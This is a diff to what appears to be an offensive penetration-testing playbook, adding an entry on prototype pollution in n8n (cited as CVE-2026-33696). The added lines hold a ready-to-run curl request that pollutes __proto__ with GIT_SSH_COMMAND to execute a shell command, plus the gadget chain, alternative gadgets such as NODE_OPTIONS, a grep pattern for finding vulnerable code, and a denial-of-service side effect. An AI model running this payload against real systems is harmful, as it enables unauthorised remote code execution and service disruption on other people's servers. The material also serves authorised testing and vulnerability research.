@@ -122,6 +122,18 @@ curl -s -X POST https://$TARGET/api/template \
 # OOB confirmation — check Interactsh for callback
 ```
 
+# Sink 4: dynamic key → __proto__ → GIT_SSH_COMMAND (n8n CVE-2026-33696)
+# Kode: customSchemas[schemaName] ??= {};
+#       customSchemas[schemaName][fieldName] = value;
+# schemaName="__proto__", fieldName="GIT_SSH_COMMAND"
+curl -s -X POST "https://$TARGET/webhook/rce" \
+  -H "Content-Type: application/json" \
+  -d '{"schemaName":"__proto__","fieldName":"GIT_SSH_COMMAND","value":"sh -c \"id\" --"}'
+# Webhook → GSuiteAdmin (pollution) → Git node (clone SSH) → command
+# Gadget lain: NODE_OPTIONS, shell, env, outputFunctionName.
+# Grep dynamic key: obj[userInput] ??= {}; obj[userInput][field] = value
+# Side effect: TypeORM for..in → EntityPropertyNotFoundError → DoS.
+
 ---
 
 ## Phase 4 — Express Trust Proxy Abuse
